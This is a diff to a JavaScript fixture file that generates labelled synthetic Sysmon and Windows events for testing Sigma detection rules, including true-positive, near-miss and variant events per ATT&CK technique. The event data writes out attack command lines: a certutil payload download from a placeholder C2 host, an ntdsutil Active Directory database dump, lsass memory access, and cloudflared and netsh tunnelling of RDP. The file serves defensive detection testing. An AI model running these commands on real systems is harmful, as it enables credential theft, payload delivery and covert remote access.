@@ -3,7 +3,8 @@
    burst (correlation rules only): copies of tp generated inside the rule's timespan, cycling the listed values.
    Placeholders: {H} host prefix, {D} domain, {U} user, {C2} C2 domain, {IP} external IP, {EXT} ransom extension,
    {HEX32} a fresh 32-char hex label, {N} the copy number. All names and addresses are reserved/documentation values.
-   tools/test/sigma_events.py executes every Sigma rule against these events: tp must match, nm must not. */
+   tools/test/sigma_events.py executes every Sigma rule against these events: tp must match, nm must not.
+   Rules in VAR (08b_variants.js) also get variant events (wk_expect: variant), built from tp[0], after the near misses. */
 const EV_ENV={
   "windows/process_creation":{EventID:1,Channel:"Microsoft-Windows-Sysmon/Operational"},
   "windows/file_event":{EventID:11,Channel:"Microsoft-Windows-Sysmon/Operational"},
@@ -36,7 +37,8 @@ const EVT={
  "T1055":{tp:[{SourceImage:"C:\\Users\\Public\\Libraries\\sync.exe",TargetImage:"C:\\Windows\\explorer.exe",StartFunction:"LoadLibraryW"}],
   nm:[{SourceImage:"C:\\Program Files\\NVDA\\nvda.exe",TargetImage:"C:\\Windows\\explorer.exe",StartFunction:"LoadLibraryW"}]},
  "T1003.001":{tp:[{SourceImage:"C:\\Users\\{U}\\AppData\\Local\\Temp\\pd64.exe",TargetImage:"C:\\Windows\\system32\\lsass.exe",GrantedAccess:"0x1fffff"}],
-  nm:[{SourceImage:"C:\\Users\\{U}\\AppData\\Local\\Temp\\perfhelper.exe",TargetImage:"C:\\Windows\\system32\\lsass.exe",GrantedAccess:"0x1000"}]},
+  nm:[{SourceImage:"C:\\Users\\{U}\\AppData\\Local\\Temp\\perfhelper.exe",TargetImage:"C:\\Windows\\system32\\lsass.exe",GrantedAccess:"0x1000"},
+      {SourceImage:"C:\\Windows\\System32\\svchost.exe",TargetImage:"C:\\Windows\\system32\\lsass.exe",GrantedAccess:"0x1410"}]},
  "T1003.003":{tp:[{Image:"C:\\Windows\\System32\\ntdsutil.exe",CommandLine:"ntdsutil.exe \"ac i ntds\" \"ifm\" \"create full C:\\ProgramData\\ifm\" q q"}],
   nm:[{Image:"C:\\Windows\\System32\\vssadmin.exe",CommandLine:"vssadmin.exe list shadows"}]},
  "T1558.003":{tp:[{EventID:4769,TargetUserName:"{U}@{D}",ServiceName:"svc_sql",TicketEncryptionType:"0x17",IpAddress:"::ffff:10.20.4.31",Status:"0x0"}],
@@ -77,7 +79,8 @@ const EVT={
  "T1105":{tp:[{Image:"C:\\Windows\\System32\\certutil.exe",CommandLine:"certutil.exe -urlcache -split -f http://{C2}/a.bin C:\\ProgramData\\a.bin"}],
   nm:[{Image:"C:\\Windows\\System32\\certutil.exe",CommandLine:"certutil.exe -verify C:\\Certs\\root.cer"}]},
  "T1219":{tp:[{Image:"C:\\Users\\{U}\\Downloads\\AnyDesk.exe",CommandLine:"\"C:\\Users\\{U}\\Downloads\\AnyDesk.exe\" --start-with-win --silent"}],
-  nm:[{Image:"C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe",CommandLine:"\"C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe\" --service"}]},
+  nm:[{Image:"C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe",CommandLine:"\"C:\\Program Files\\Sanctioned\\AnyDesk\\AnyDesk.exe\" --service"},
+      {Image:"C:\\Program Files\\Sanctioned\\NetSupport\\client32.exe",OriginalFileName:"client32.exe",CommandLine:"\"C:\\Program Files\\Sanctioned\\NetSupport\\client32.exe\""}]},
  "T1572":{tp:[{Image:"C:\\ProgramData\\cf\\cloudflared.exe",CommandLine:"cloudflared.exe tunnel --url rdp://localhost:3389"}],
   nm:[{Image:"C:\\Windows\\System32\\OpenSSH\\ssh.exe",CommandLine:"ssh.exe {U}@bastion.{D}"}]},
  "T1090.001":{tp:[{Image:"C:\\Windows\\System32\\netsh.exe",CommandLine:"netsh interface portproxy add v4tov4 listenport=8443 connectaddress=10.20.4.15 connectport=3389"}],
@@ -136,8 +139,9 @@ function evFill(v,ctx,n,rnd){
   return v.replace(/\{HEX32\}/g,()=>{let s="";for(let i=0;i<32;i++)s+="0123456789abcdef"[Math.floor(rnd()*16)];return s;})
           .replace(/\{N\}/g,String(n)).replace(/\{(\w+)\}/g,(m,k)=>ctx[k]!==undefined?String(ctx[k]).replace(/\[\.\]/g,"."):m);
 }
-/* Build the labelled sample events for one rule in a scenario. t0 = epoch ms for the first event. */
-function ruleEvents(id,d,t0){
+/* Build the labelled sample events for one rule in a scenario. t0 = epoch ms for the first event.
+   Variants follow the near misses, only those this scenario's actor would use; opt.soph overrides the tier (5 = all). */
+function ruleEvents(id,d,t0,opt){
   const e=EVT[id],R0=DET[id];if(!e||!R0)return [];
   const rnd=mulberry32(xmur3(d.seedStr+"|ev|"+id)());
   const host=(R0.ls.product==="windows")?d.ctx.H+"-SRV-03."+d.ctx.D:undefined;
@@ -155,6 +159,9 @@ function ruleEvents(id,d,t0){
   } else e.tp.forEach((ev,i)=>{out.push(mk(ev,"fire",i+1));t+=ri2(rnd,20,90)*1000;});
   t+=ri2(rnd,60,300)*1000;
   e.nm.forEach((ev,i)=>{out.push(mk(ev,"quiet",i+1));t+=ri2(rnd,20,90)*1000;});
+  varFor(id,(opt&&opt.soph)||d.soph).forEach((v,i)=>{
+    const ex={wk_variant:v.c,wk_variant_why:v.why,wk_ms:v.ms,wk_packaged_catches:v.caught};if(HARD[id])ex.wk_hardened_catches=v.hard;
+    out.push(mk(Object.assign({},e.tp[0],v.ev),"variant",i+1,ex));t+=ri2(rnd,20,90)*1000;});
   return out;
 }
 function ri2(rnd,a,b){return a+Math.floor(rnd()*(b-a+1));}
